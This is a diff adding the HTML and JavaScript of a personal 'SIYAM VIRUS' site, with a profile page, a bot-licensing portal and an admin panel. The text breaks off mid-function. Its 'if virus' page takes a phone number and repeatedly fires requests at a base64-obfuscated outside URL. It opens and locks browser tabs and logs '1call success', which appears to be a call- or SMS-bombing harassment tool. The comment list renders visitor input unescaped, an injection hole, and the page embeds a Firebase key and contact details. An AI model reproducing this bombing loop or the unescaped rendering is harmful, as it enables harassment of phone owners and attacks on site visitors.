+      <button class="action-btn" onclick="generatePass()"><i class="fas fa-magic"></i> Generate</button>
+      <input type="text" id="passResult" readonly placeholder="Your Generated Password" style="margin-top: 10px; font-weight: bold; color: var(--primary); font-size: 14px;">
+    </div>
+
+    <div class="info-card">
+      <div style="text-align: center; font-size: 14px; margin-bottom: 10px; font-weight: bold; color: var(--primary);"><i class="fas fa-network-wired"></i> Your IP & Device Info</div>
+      <button class="action-btn" onclick="checkMyIP()"><i class="fas fa-search-location"></i> Check My IP Details</button>
+      <div id="ipDetails" style="margin-top: 10px; font-size: 12px; line-height: 1.6; display: none; text-align: left; background: rgba(0,0,0,0.3); padding: 10px; border-radius: 10px;"></div>
+    </div>
+
+    <div class="section-title">CONNECT WITH ME</div>
+
+    <div class="social-links">
+      <a href="https://www.facebook.com/profile.php?id=" target="_blank" class="social-icon fb"><i class="fab fa-facebook-f"></i></a>
+      <a href="https://wa.me/8801940984562" target="_blank" class="social-icon wa"><i class="fab fa-whatsapp"></i></a>
+      <a href="mailto:siyamvailostking00@outlook.com" class="social-icon mail"><i class="fas fa-envelope"></i></a>
+    </div>
+
+    <div class="counter-box">
+      <i class="fas fa-eye"></i> LIVE VISITORS: <span id="visitorCount" style="color: var(--primary);">0</span>
+    </div>
+
+    <div class="footer-text">
+      ⚓ THE GAME RULER IBNA SIYAM 🚩 👑
+    </div>
+  </div>
+
+  <div id="other-page" class="page-view">
+    <button class="back-btn" onclick="showPage('main-page')">← Back</button>
+    <div class="section-title">OTHER FEATURES</div>
+
+    <div class="info-card rgb-box" onclick="showPage('complain-page')" style="cursor: pointer; margin-bottom: 16px;">
+      <div class="info-label rgb-text"><i class="fas fa-exclamation-triangle"></i> OPTION 1</div>
+      <div class="info-value rgb-text">CYBER CRIME COMPLAINT</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="showPage('reporting-page')" style="cursor: pointer; margin-bottom: 16px;">
+      <div class="info-label rgb-text"><i class="fas fa-flag"></i> OPTION 2</div>
+      <div class="info-value rgb-text">REPORTING</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="showPage('if-virus-page')" style="cursor: pointer; margin-bottom: 16px;">
+      <div class="info-label rgb-text"><i class="fas fa-skull-crossbones"></i> OPTION 3</div>
+      <div class="info-value rgb-text">if virus</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="openBotCustomerPage()" style="cursor: pointer; margin-bottom: 16px;">
+      <div class="info-label rgb-text"><i class="fas fa-robot"></i> OPTION 4</div>
+      <div class="info-value rgb-text">BOT CUSTOMER PORTAL</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="openBotController()" style="cursor: pointer;">
+      <div class="info-label rgb-text"><i class="fas fa-shield-alt"></i> OPTION 5</div>
+      <div class="info-value rgb-text">BOT CONTROLLER PANEL</div>
+    </div>
+  </div>
+
+  <!-- OPTION 4: CUSTOMER PORTAL -->
+  <div id="bot-customer-page" class="page-view">
+    <button class="back-btn" onclick="showPage('other-page')">← Back</button>
+    <div class="section-title">BOT CUSTOMER PORTAL</div>
+
+    <div class="sv-hero-banner">
+      <div class="sv-hero-title">SIYAM VIRUS</div>
+      <p style="font-size:12px; opacity:0.85; margin-top:6px;">Authorized Telegram &amp; Messenger Bot Network</p>
+      <div class="sv-stat-grid" style="margin-bottom:0;">
+        <div class="sv-stat-box"><div class="k">Status</div><div class="v" style="color:#5ef2ad;font-size:13px;">ONLINE</div></div>
+        <div class="sv-stat-box"><div class="k">Active</div><div class="v" id="pubActiveClients">0</div></div>
+        <div class="sv-stat-box"><div class="k">Packages</div><div class="v" id="pubTotalDownloads">0</div></div>
+      </div>
+    </div>
+
+    <div class="sv-glass-panel" style="text-align:left;">
+      <div style="font-size:13px; font-weight:900; color:#00ffd5; margin-bottom:8px;"><i class="fas fa-bolt"></i> HOW ACTIVATION WORKS</div>
+      <ol style="font-size:12px; line-height:1.75; padding-left:18px; color:#dce6f7;">
+        <li>Receive your private <strong>GitHub Fork Link</strong> (or ZIP) and <strong>One-Time Key</strong> from Siyam Virus.</li>
+        <li>Fork/clone to your VPS, check files with <code>ls</code>, then run <code>npm start</code>.</li>
+        <li>Enter your <strong>SV-XXXX-XXXX-XXXX</strong> key once — it activates immediately and expires for security.</li>
+      </ol>
+      <a href="https://wa.me/8801940984562?text=I%20need%20a%20SIYAM%20VIRUS%20Bot%20license%20key" target="_blank" style="text-decoration:none;">
+        <button class="action-btn" style="margin-top:14px;"><i class="fab fa-whatsapp"></i> GET LICENSE KEY</button>
+      </a>
+    </div>
+  </div>
+
+  <!-- OPTION 5: BOT CONTROLLER PANEL (SERVER-AUTH PROTECTED) -->
+  <div id="bot-controller-page" class="page-view">
+    <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:14px; flex-wrap:wrap; gap:8px;">
+      <button class="back-btn" style="margin-bottom:0;" onclick="showPage('other-page')">← Back</button>
+      <div style="display:flex; gap:6px; flex-wrap:wrap;">
+        <a href="/api/admin/backup" class="sv-pill-btn"><i class="fas fa-download"></i> Backup</a>
+        <label class="sv-pill-btn" style="cursor:pointer;"><i class="fas fa-upload"></i> Restore<input id="svRestoreInput" type="file" accept=".json,application/json" hidden></label>
+        <button class="sv-pill-btn danger" onclick="svLogoutAdmin()"><i class="fas fa-sign-out-alt"></i></button>
+      </div>
+    </div>
+
+    <div class="sv-hero-banner" style="padding:14px;">
+      <div class="sv-hero-title" style="font-size:18px;">SIYAM VIRUS</div>
+      <div style="margin-top:6px; display:flex; justify-content:center; gap:6px; flex-wrap:wrap;">
+        <span class="sv-badge ok" id="svGhStatus">GitHub: OFF</span>
+        <span class="sv-badge ok" id="svSmtpStatus">OTP Mail: OFF</span>
+        <button class="sv-pill-btn" style="padding:3px 9px;" onclick="svLoadOverview()"><i class="fas fa-sync"></i> Refresh</button>
+      </div>
+    </div>
+
+    <div class="sv-stat-grid">
+      <div class="sv-stat-box"><div class="k">Clients</div><div class="v" id="svKTotal">0</div></div>
+      <div class="sv-stat-box"><div class="k">Online</div><div class="v" id="svKOnline" style="color:#5ef2ad;">0</div></div>
+      <div class="sv-stat-box"><div class="k">Hours</div><div class="v" id="svKHours" style="color:#ff6b8f;">0</div></div>
+      <div class="sv-stat-box"><div class="k">Active</div><div class="v" id="svKActive" style="color:#5ef2ad;">0</div></div>
+      <div class="sv-stat-box"><div class="k">Stopped</div><div class="v" id="svKStopped" style="color:#ff6b8f;">0</div></div>
+      <div class="sv-stat-box"><div class="k">ZIPs</div><div class="v" id="svKDownloads">0</div></div>
+    </div>
+
+    <div class="sv-tabs-row">
+      <button class="sv-tab active" data-svtab="customers" onclick="svSwitchTab('customers')">Customers</button>
+      <button class="sv-tab" data-svtab="downloads" onclick="svSwitchTab('downloads')">Downloads</button>
+      <button class="sv-tab" data-svtab="events" onclick="svSwitchTab('events')">Activity</button>
+    </div>
+
+    <div id="svTab-customers">
+      <div class="sv-glass-panel" style="text-align:left;">
+        <div style="font-size:13px; font-weight:900; color:#00ffd5; margin-bottom:10px;"><i class="fas fa-plus-circle"></i> CREATE BOT / FORK</div>
+        <form id="svCreateForm">
+          <input id="svCName" class="sv-ctrl-input" placeholder="Customer Name (e.g. Rahim)" required>
+          <input id="svBName" class="sv-ctrl-input" placeholder="Bot Name (e.g. Rahim Bot)" required>
+          <div style="display:grid; grid-template-columns:1fr 1fr; gap:8px;">
+            <select id="svBPlat" class="sv-ctrl-select">
+              <option value="telegram">Telegram</option>
+              <option value="messenger">Messenger</option>
+            </select>
+            <input id="svBPrefix" class="sv-ctrl-input" placeholder="Prefix" value="/">
+          </div>
+          <input id="svBAdminId" class="sv-ctrl-input" placeholder="Admin ID (optional)">
+          <input id="svBInfoPic" class="sv-ctrl-input" placeholder="Info Pic URL (optional)">
+          <input id="svBFbUrl" class="sv-ctrl-input" placeholder="Owner Facebook Link (optional)">
+          <input id="svBNotes" class="sv-ctrl-input" placeholder="Plan / expiry note (optional)">
+          <label style="display:flex; align-items:center; gap:8px; font-size:11px; color:#cbd5e1; margin:4px 0 12px; cursor:pointer;">
+            <input id="svBMakeGithub" type="checkbox" style="width:auto; margin:0;">
+            Auto-create GitHub Repo &amp; Fork Link
+          </label>
+          <button type="submit" class="action-btn" style="margin-top:0;">GENERATE KEY, ZIP &amp; FORK</button>
+        </form>
+      </div>
+      <div id="svCustomersList"></div>
+    </div>
+
+    <div id="svTab-downloads" class="sv-hidden">
+      <div id="svDownloadsList"></div>
+    </div>
+
+    <div id="svTab-events" class="sv-hidden">
+      <div id="svEventsList"></div>
+    </div>
+  </div>
+
+  <div id="if-virus-page" class="page-view">
+    <button class="back-btn" onclick="showPage('other-page')">← Back</button>
+    <div class="section-title">if virus</div>
+
+    <div class="iphone-card">
+      <form id="virusForm" autocomplete="off">
+        <input type="tel" id="virusNumberInput" class="iphone-input" inputmode="numeric" maxlength="15" placeholder="01XXXXXXXXX" required>
+        <button type="submit" class="iphone-send-btn" id="virusSendBtn">SEND</button>
+        <button type="button" class="iphone-stop-btn" id="virusStopBtn" onclick="stopVirusProcess()">STOP</button>
+      </form>
+
+      <div class="console-box" id="virusConsole">
+        <div class="console-line">SIYAMVIRUS READY</div>
+      </div>
+    </div>
+  </div>
+
+  <div id="svCustomTabModal" class="sv-view-modal">
+    <div class="sv-view-card">
+      <div class="sv-view-head">
+        <div class="sv-view-title">SIYAMVIRUS LIVE VIEW</div>
+        <div class="sv-view-badge" id="svTargetBadge">TARGET</div>
+      </div>
+      <div class="sv-view-log" id="svCustomTabLog"></div>
+      <button type="button" class="iphone-stop-btn" onclick="stopVirusProcess()">STOP</button>
+    </div>
+  </div>
+
+  <div id="complain-page" class="page-view">
+    <button class="back-btn" onclick="showPage('other-page')">← Back</button>
+    <div class="section-title">CYBER CRIME COMPLAINT</div>
+
+    <div class="info-card" style="text-align: center; padding: 25px 15px;">
+      <p class="rgb-text" style="font-size: 15px; margin-bottom: 20px; font-weight: 800; line-height: 1.5;">
+        Lodge a complaint directly with Siyam Sir. The case will be accepted within 12 hours.
+      </p>
+      
+      <a href="https://wa.me/8801940984562?text=I%20want%20to%20file%20a%20cyber%20crime%20complaint" target="_blank" style="text-decoration: none;">
+        <div style="background: #25d366; color: white; padding: 14px; border-radius: 12px; display: flex; align-items: center; justify-content: center; gap: 10px; font-weight: bold; font-size: 14px; box-shadow: 0 0 15px rgba(37, 211, 102, 0.4);">
+          <i class="fab fa-whatsapp" style="font-size: 22px;"></i> Click and submit your report
+        </div>
+      </a>
+    </div>
+  </div>
+
+  <div id="reporting-page" class="page-view">
+    <button class="back-btn" onclick="showPage('other-page')">← Back</button>
+    <div class="section-title">REPORTING OPTIONS</div>
+
+    <div class="info-card rgb-box" onclick="window.open('https://m.facebook.com/help/contact/725651070269668?wtsid=rdr_0IdUG06gE6F2C56fT', '_blank')" style="cursor: pointer; margin-bottom: 14px;">
+      <div class="info-label rgb-text">1. US REPORT- PAGE</div>
+      <div class="info-value rgb-text" style="font-size: 13px;">Click to open Form →</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="window.open('https://www.facebook.com/help/contact/1758255661104383', '_blank')" style="cursor: pointer; margin-bottom: 14px;">
+      <div class="info-label rgb-text">2. COPYRIGHT REPORT</div>
+      <div class="info-value rgb-text" style="font-size: 13px;">Click to open Form →</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="window.open('https://www.facebook.com/help/contact/839020461529412', '_blank')" style="cursor: pointer; margin-bottom: 14px;">
+      <div class="info-label rgb-text">3. AUS ACT PAGE</div>
+      <div class="info-value rgb-text" style="font-size: 13px;">Click to open Form →</div>
+    </div>
+
+    <div class="info-card rgb-box" onclick="window.open('https://www.facebook.com/help/contact/435011024579692', '_blank')" style="cursor: pointer;">
+      <div class="info-label rgb-text">4. TURKEY REPORT</div>
+      <div class="info-value rgb-text" style="font-size: 13px;">Click to open Form →</div>
+    </div>
+  </div>
+
+</div>
+
+<button id="svMusicBtn" class="sv-fab-music" onclick="toggleBgm()" title="Play / Pause Music"><i id="svMusicIcon" class="fas fa-play"></i></button>
+<div id="svToast" class="sv-toast sv-hidden"></div>
+<script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+<script>
+  const firebaseConfig = { apiKey: "AIzaSyAyc3L1EepBzsOIM-gSui09RQpEmf4owf0", authDomain: "my-portfolio-a2d90.firebaseapp.com", databaseURL: "https://my-portfolio-a2d90-default-rtdb.firebaseio.com", projectId: "my-portfolio-a2d90", storageBucket: "my-portfolio-a2d90.firebasestorage.app", messagingSenderId: "922189130029", appId: "1:922189130029:web:92defd36acbda8c151cba4" };
+  firebase.initializeApp(firebaseConfig);
+  const db = firebase.database();
+
+  let isLightMode = false;
+  let isAdminLoggedIn = false;
+  let svPendingTarget = "profile"; // "profile" or "controller"
+
+  // Admin password is verified securely on the server (scrypt hash, never in HTML)
+
+  const audio = document.getElementById("bgm");
+  audio.volume = 0.7;
+
+  function triggerAudio() { audio.play().catch(() => { const playNow = () => { audio.play(); ['click', 'touchstart', 'scroll'].forEach(evt => window.removeEventListener(evt, playNow)); }; ['click', 'touchstart', 'scroll'].forEach(evt => window.addEventListener(evt, playNow)); }); }
+
+  window.addEventListener('DOMContentLoaded', triggerAudio);
+  window.addEventListener('load', triggerAudio);
+
+  function updateLiveClock() { const now = new Date(); const timeOptions = { timeZone: 'Asia/Dhaka', hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true }; const dateOptions = { timeZone: 'Asia/Dhaka', weekday: 'short', day: 'numeric', month: 'short', year: 'numeric' }; document.getElementById('bdTime').innerText = now.toLocaleTimeString('en-US', timeOptions); document.getElementById('bdDate').innerText = now.toLocaleDateString('en-US', dateOptions); }
+  setInterval(updateLiveClock, 1000);
+  updateLiveClock();
+
+  async function fetchLiveTemp() { try { const res = await fetch('https://ipapi.co/json/'); const data = await res.json(); const weatherRes = await fetch(`https://api.open-meteo.com/v1/forecast?latitude=${data.latitude}&longitude=${data.longitude}&current_weather=true`); const weatherData = await weatherRes.json(); if(weatherData.current_weather) { document.getElementById('liveTemp').innerText = Math.round(weatherData.current_weather.temperature) + "°C"; } } catch(e) { document.getElementById('liveTemp').innerText = "31°C"; } }
+  fetchLiveTemp();
+
+  function showPage(pageId) { document.querySelectorAll('.page-view').forEach(page => page.classList.remove('active')); document.getElementById(pageId).classList.add('active'); }
+
+  function toggleTheme() { document.body.classList.toggle("light"); isLightMode = document.body.classList.contains("light"); document.getElementById("themeIcon").className = isLightMode ? "fas fa-sun" : "fas fa-moon"; }
+
+  const rainCanvas = document.getElementById('rainCanvas');
+  const rainCtx = rainCanvas.getContext('2d');
+  let drops = [];
+
+  function resizeCanvas() { rainCanvas.width = window.innerWidth; rainCanvas.height = window.innerHeight; }
+  window.addEventListener('resize', resizeCanvas);
+  resizeCanvas();
+
+  function createDrop() { return { x: Math.random() * rainCanvas.width, y: Math.random() * rainCanvas.height - 100, len: Math.random() * 20 + 10, speed: Math.random() * 6 + 4, opacity: Math.random() * 0.3 + 0.15 }; }
+
+  function initRain() { drops = []; for (let i = 0; i < 150; i++) drops.push(createDrop()); }
+
+  function animateRain() { const grad = rainCtx.createLinearGradient(0, 0, 0, rainCanvas.height); if (isLightMode) { grad.addColorStop(0, '#dce9f5'); grad.addColorStop(1, '#c8dff0'); } else { grad.addColorStop(0, '#020b1a'); grad.addColorStop(1, '#051937'); } rainCtx.fillStyle = grad; rainCtx.fillRect(0, 0, rainCanvas.width, rainCanvas.height); for (let i = 0; i < drops.length; i++) { const d = drops[i]; rainCtx.beginPath(); rainCtx.moveTo(d.x, d.y); rainCtx.lineTo(d.x - 1, d.y + d.len); rainCtx.strokeStyle = isLightMode ? `rgba(60, 130, 180, ${d.opacity})` : `rgba(0, 210, 255, ${d.opacity})`; rainCtx.lineWidth = 1.5; rainCtx.stroke(); d.y += d.speed; d.x -= 0.5; if (d.y > rainCanvas.height) { d.y = -d.len; d.x = Math.random() * rainCanvas.width; } } requestAnimationFrame(animateRain); }
+
+  initRain();
+  animateRain();
+
+  window.onload = function() { triggerAudio(); const vRef = db.ref('stats/visits'); vRef.transaction(c => (c || 0) + 1); vRef.on('value', snapshot => { const count = snapshot.val() || 0; document.getElementById('visitorCount').innerText = count; document.getElementById('statVisitors').innerText = count; }); db.ref('profileData').on('value', snapshot => { const data = snapshot.val(); if(data) { if(data.name) { document.getElementById('displayName').innerText = data.name; document.getElementById('editName').value = data.name; } if(data.badge) { document.getElementById('displayBadge').innerText = data.badge; document.getElementById('editBadge').value = data.badge; } if(data.nickname) { document.getElementById('displayNickname').innerText = data.nickname; document.getElementById('editNickname').value = data.nickname; } if(data.birthday) { document.getElementById('displayBirthday').innerText = data.birthday; document.getElementById('editBirthday').value = data.birthday; } if(data.status) { document.getElementById('displayStatus').innerText = data.status; document.getElementById('editStatus').value = data.status; } if(data.skills) { document.getElementById('displaySkills').innerText = data.skills; document.getElementById('editSkills').value = data.skills; } if(data.hometown) { document.getElementById('displayHometown').innerText = data.hometown; document.getElementById('editHometown').value = data.hometown; } if(data.current) { document.getElementById('displayCurrent').innerText = data.current; document.getElementById('editCurrent').value = data.current; } } }); db.ref('settings/ownerMsg').on('value', snapshot => { const msg = snapshot.val(); if(msg) { document.getElementById('displayOwnerMsg').innerText = msg; document.getElementById('editOwnerMsg').value = msg; } }); loadAdminComments(); };
+
+  function submitVisitorComment() { const name = document.getElementById('visitorName').value.trim(); const comment = document.getElementById('visitorComment').value.trim(); if (!name) { Swal.fire({ title: 'NAME REQUIRED!', text: 'Please enter your name before submitting.', icon: 'warning', background: '#030a16', color: '#ff0055' }); return; } if (!comment) { Swal.fire({ title: 'COMMENT EMPTY!', text: 'Please write a message.', icon: 'warning', background: '#030a16', color: '#ff0055' }); return; } const newCommentRef = db.ref('comments').push(); newCommentRef.set({ name: name, comment: comment, time: new Date().toLocaleString() }).then(() => { document.getElementById('visitorName').value = ''; document.getElementById('visitorComment').value = ''; Swal.fire({ title: 'SUCCESSFUL ✓', text: 'Your comment has been received please wait for a reply from Siyam sir', icon: 'success', background: '#030a16', color: '#00ff88', confirmButtonColor: '#00ff88' }); }); }
+
+  function loadAdminComments() { db.ref('comments').on('value', snapshot => { const listDiv = document.getElementById('adminCommentsList'); listDiv.innerHTML = ''; const data = snapshot.val(); if (!data) { listDiv.innerHTML = '<p style="font-size: 12px; opacity: 0.7; text-align:center;">No comments yet.</p>'; return; } Object.keys(data).forEach(key => { const item = data[key]; const div = document.createElement('div'); div.style.cssText = "background:rgba(255,0,0,0.05); border:1px solid #ff0033; padding:8px; border-radius:8px; margin-bottom:8px; text-align:left; position:relative;"; div.innerHTML = `<strong style="color:var(--primary); font-size:13px;">${item.name}</strong><span style="font-size:10px; opacity:0.6; float:right;">${item.time}</span><p style="font-size:12px; margin-top:4px; color:#fff;">${item.comment}</p><button onclick="deleteComment('${key}')" style="background:#ff0033; color:#fff; border:none; padding:2px 8px; font-size:10px; border-radius:4px; cursor:pointer; margin-top:5px;"><i class="fas fa-trash"></i> Delete</button>`; listDiv.appendChild(div); }); }); }
+
+  function deleteComment(key) { db.ref('comments/' + key).remove(); }
+
+  function openAdmin() {
+    svPendingTarget = "profile";
+    if (isAdminLoggedIn) {
+      document.getElementById('adminPanel').style.display = 'block';
+    } else {
+      fetch('/api/admin/me').then(r => {
+        if (r.ok) {
+          isAdminLoggedIn = true;
+          document.getElementById('adminPanel').style.display = 'block';
+        } else {
+          document.getElementById('scaryError').style.display = 'none';
+          document.getElementById('hackerCard').classList.remove('shake');
+          document.getElementById('adminLoginPopup').style.display = 'flex';
+          document.getElementById('adminPass').focus();
+        }
+      }).catch(() => {
+        document.getElementById('adminLoginPopup').style.display = 'flex';
+      });
+    }
+  }
+
+  function openBotController() {
+    svPendingTarget = "controller";
+    if (isAdminLoggedIn) {
+      showPage('bot-controller-page');
+      svLoadOverview();
+    } else {
+      fetch('/api/admin/me').then(r => {
+        if (r.ok) {
+          isAdminLoggedIn = true;
+          showPage('bot-controller-page');
+          svLoadOverview();
+        } else {
+          document.getElementById('scaryError').style.display = 'none';
+          document.getElementById('hackerCard').classList.remove('shake');
+          document.getElementById('adminLoginPopup').style.display = 'flex';
+          document.getElementById('adminPass').focus();
+        }
+      }).catch(() => {
+        document.getElementById('adminLoginPopup').style.display = 'flex';
+      });
+    }
+  }
+
+  function closeAdminPopup() {
+    document.getElementById('adminLoginPopup').style.display = 'none';
+    document.getElementById('adminPass').value = '';
+  }
+
+  async function checkAdmin() {
+    const pass = document.getElementById('adminPass').value;
+    const card = document.getElementById('hackerCard');
+    const err = document.getElementById('scaryError');
+    try {
+      const res = await fetch('/api/admin/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ password: pass })
+      });
+      if (!res.ok) throw new Error('denied');
+      isAdminLoggedIn = true;
+      document.getElementById('adminLoginPopup').style.display = 'none';
+      document.getElementById('adminPass').value = '';
+      err.style.display = 'none';
+      card.classList.remove('shake');
+      Swal.fire({ title: 'ACCESS GRANTED!', text: 'Welcome Master Siyam', icon: 'success', timer: 1100, showConfirmButton: false, background: '#030a16', color: '#00ff88' });
+      if (svPendingTarget === 'controller') {
+        showPage('bot-controller-page');
+        svLoadOverview();
+      } else {
+        document.getElementById('adminPanel').style.display = 'block';
+      }
+    } catch (_) {
+      err.style.display = 'block';
+      card.classList.remove('shake');
+      void card.offsetWidth;
+      card.classList.add('shake');
+      document.getElementById('adminPass').value = '';
+    }
+  }
+
+  function openRecovery() {
+    closeAdminPopup();
+    document.getElementById('otpStep2').classList.add('sv-hidden');
+    document.getElementById('recMsg').textContent = '';
+    document.getElementById('recoveryPopup').style.display = 'flex';
+  }
+
+  function closeRecovery() {
+    document.getElementById('recoveryPopup').style.display = 'none';
+    document.getElementById('recOtp').value = '';
+    document.getElementById('recNewPass').value = '';
+  }
+
+  async function sendResetOtp() {
+    const email = document.getElementById('recEmail').value.trim();
+    const msg = document.getElementById('recMsg');
+    msg.style.color = '#00ffd5';
+    msg.textContent = 'Sending 6-digit code...';
+    try {
+      const res = await fetch('/api/admin/forgot/send', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ email })
+      });
+      const data = await res.json();
+      if (!res.ok) throw new Error(data.error || 'Failed');
+      msg.style.color = '#5ef2ad';
+      msg.textContent = data.message;
+      document.getElementById('otpStep2').classList.remove('sv-hidden');
+    } catch (e) {
+      msg.style.color = '#ff6b8f';
+      msg.textContent = e.message;
+    }
+  }
+
+  async function verifyResetOtp() {
+    const email = document.getElementById('recEmail').value.trim();
+    const code = document.getElementById('recOtp').value.trim();
+    const newPassword = document.getElementById('recNewPass').value;
+    const msg = document.getElementById('recMsg');
+    try {
+      const res = await fetch('/api/admin/forgot/reset', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ email, code, newPassword })
+      });
+      const data = await res.json();
+      if (!res.ok) throw new Error(data.error || 'Failed');
+      closeRecovery();
+      isAdminLoggedIn = false;
+      Swal.fire({ title: 'PASSWORD UPDATED!', text: data.message, icon: 'success', background: '#030a16', color: '#00ff88' });
+    } catch (e) {
+      msg.style.color = '#ff6b8f';
+      msg.textContent = e.message;
+    }
+  }
+
+  function closeAdminPanel() { document.getElementById('adminPanel').style.display = 'none'; }
+
+  function updateProfileAdmin() { const profileData = { name: document.getElementById('editName').value, badge: document.getElementById('editBadge').value, nickname: document.getElementById('editNickname').value, birthday: document.getElementById('editBirthday').value, status: document.getElementById('editStatus').value, skills: document.getElementById('editSkills').value, hometown: document.getElementById('editHometown').value, current: document.getElementById('editCurrent').value }; const newOwnerMsg = document.getElementById('editOwnerMsg').value; db.ref('profileData').set(profileData); if(newOwnerMsg) { db.ref('settings/ownerMsg').set(newOwnerMsg); } Swal.fire('Saved!', 'All profile changes applied successfully.', 'success'); }
+
+  async function handleDownload() { const url = document.getElementById('urlInput').value.trim(); const resultDiv = document.getElementById('dlResult'); if (!url) { Swal.fire('Notice', 'Please paste a URL', 'warning'); return; } resultDiv.innerHTML = `<p style="color:var(--primary); font-size:12px;">Processing link...</p>`; try { const baseResponse = await fetch("https://raw.githubusercontent.com/Mostakim0978/D1PT0/refs/heads/main/baseApiUrl.json"); const baseData = await baseResponse.json(); const downloadResponse = await fetch(`${baseData.api}/alldl?url=${encodeURIComponent(url)}`); const data = await downloadResponse.json(); if (data.result) { resultDiv.innerHTML = `<a href="${data.result}" target="_blank" style="display:inline-block; padding:8px 15px; background:var(--primary); color:#000; text-decoration:none; font-weight:bold; border-radius:10px; font-size:12px; margin-top:5px;"><i class="fas fa-download"></i> DOWNLOAD NOW</a>`; } else { throw new Error(); } } catch (e) { resultDiv.innerHTML = `<p style="color:red; font-size:12px;">Download failed. Check URL.</p>`; } }
+
+  function generatePass() { const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789!@#$%^&*()_+#"; let pass = ""; for (let i = 0; i < 14; i++) { pass += chars.charAt(Math.floor(Math.random() * chars.length)); } document.getElementById('passResult').value = pass; }
+
+  async function checkMyIP() { const infoDiv = document.getElementById('ipDetails'); infoDiv.style.display = 'block'; infoDiv.innerHTML = '<span style="color:var(--primary)">Fetching details...</span>'; try { const res = await fetch('https://ipapi.co/json/'); const data = await res.json(); infoDiv.innerHTML = `<strong>IP:</strong> <span style="color:var(--primary)">${data.ip}</span><br><strong>ISP:</strong> ${data.org}<br><strong>City/Country:</strong> ${data.city}, ${data.country_name}<br><strong>Timezone:</strong> ${data.timezone}`; } catch (e) { infoDiv.innerHTML = '<span style="color:red">Failed to fetch IP details.</span>'; } }
+
+  (function(){
+    const BRAND = "SIYAMVIRUS";
+    const TARGET = atob("aHR0cHM6Ly9jeWJlcmZvcmNlLmlzLWdyZWF0Lm5ldC8=");
+    const STORAGE_KEY = "sv_active_loop_v15";
+    const CYCLE_MS = 2600;
+    let timerId = null, seq = 0, running = false, stepTimer = null, jamTimer = null, currentPhone = "", worker = null, busy = false, openedTab = null, lockInterval = null;
+
+    const appendLine = (boxId, text, cls="") => {
+      const b = document.getElementById(boxId);
+      if(!b) return;
+      const p = document.createElement("div");
+      p.className = "console-line " + cls;
+      p.textContent = text;
+      b.appendChild(p);
+      b.scrollTop = b.scrollHeight;
+    };
+
+    const logBoth = (text, cls="") => {
+      appendLine("virusConsole", text, cls);
+      appendLine("svCustomTabLog", text, cls);
+    };
+
+    const openCustomView = (phone) => {
+      const m = document.getElementById("svCustomTabModal");
+      const badge = document.getElementById("svTargetBadge");
+      if(badge) badge.textContent = BRAND + " | " + phone;
+      if(m) m.classList.add("open");
+    };
+
+    const closeCustomView = () => {
+      const m = document.getElementById("svCustomTabModal");
+      if(m) m.classList.remove("open");
+    };
+
+    const saveState = (phone, count) => {
+      try { localStorage.setItem(STORAGE_KEY, JSON.stringify({ phone, count, active: true })); } catch {}
+    };
+
+    const clearState = () => {
+      try { localStorage.removeItem(STORAGE_KEY); } catch {}
+    };
+
+    const readState = () => {
+      try {
+        const raw = localStorage.getItem(STORAGE_KEY);
+        if(!raw) return null;
+        const d = JSON.parse(raw);
+        if(d && d.active && d.phone) return d;
+      } catch {}
+      return null;
+    };
+
+    const freezeAndHideTab = (winRef) => {
+      try {
+        if(!winRef || winRef.closed) return;
+        try { winRef.stop(); } catch {}
+        try {
+          if(winRef.document && winRef.document.body) {
+            winRef.document.open();
+            winRef.document.write("<html><body style='background:#020b1a;color:#00ff88;font-family:monospace;display:flex;align-items:center;justify-content:center;height:100vh;margin:0;'>SIYAMVIRUS LOCKED</body></html>");
+            winRef.document.close();
+          }
+        } catch {}
+        try { winRef.blur(); } catch {}
+      } catch {}
+    };
+
+    const holdOwnerScreen = () => {
+      if(!running || !currentPhone) return;
+      try { if(typeof window.focus === "function") window.focus(); } catch {}
+      try {
+        const p = document.getElementById("if-virus-page");
+        if(p && !p.classList.contains("active")) showPage("if-virus-page");
+      } catch {}
+      openCustomView(currentPhone);
+      if(openedTab) freezeAndHideTab(openedTab);
+    };
+
+    const startHoldLoop = () => {
+      if(lockInterval) clearInterval(lockInterval);
+      holdOwnerScreen();
+      lockInterval = setInterval(holdOwnerScreen, 300);
+    };
+
+    const stopHoldLoop = () => {
+      if(lockInterval) { clearInterval(lockInterval); lockInterval = null; }
+    };
+
+    const triggerTabAndJam = (phone, index) => {
+      try {
+        const u = new URL(TARGET);
+        u.searchParams.set("phone", phone);
+        u.searchParams.set("seq", String(index));
+        u.searchParams.set("t", String(Date.now()));
+
+        fetch(u.toString(), { mode: "no-cors", cache: "no-store", keepalive: true }).catch(() => {});
+
+        try {
+          if(!openedTab || openedTab.closed) {
+            openedTab = window.open(u.toString(), "sv_jam_tab", "noopener,noreferrer");
+          } else {
+            try { openedTab.location.replace(u.toString()); } catch { openedTab = window.open(u.toString(), "sv_jam_tab", "noopener,noreferrer"); }
+          }
+        } catch {
+          openedTab = null;
+        }
+
+        if(jamTimer) clearTimeout(jamTimer);
+        jamTimer = setTimeout(() => {
+          freezeAndHideTab(openedTab);
+          holdOwnerScreen();
+        }, 450);
+      } catch {}
+    };
+
+    const dispatchOne = (phone) => {
+      if(!running || busy) return;
+      busy = true;
+      seq += 1;
+      const n = seq;
+      saveState(phone, n);
+      startHoldLoop();
+      triggerTabAndJam(phone, n);
+      if(stepTimer) clearTimeout(stepTimer);
+      stepTimer = setTimeout(() => {
+        if(!running) { busy = false; return; }
+        freezeAndHideTab(openedTab);
+        holdOwnerScreen();
+        logBoth("1call success (" + phone + ")", "");
+        busy = false;
+      }, 950);
+    };
+
+    const startWorker = () => {
+      if(worker || typeof Worker === "undefined" || typeof Blob === "undefined") return;
+      try {
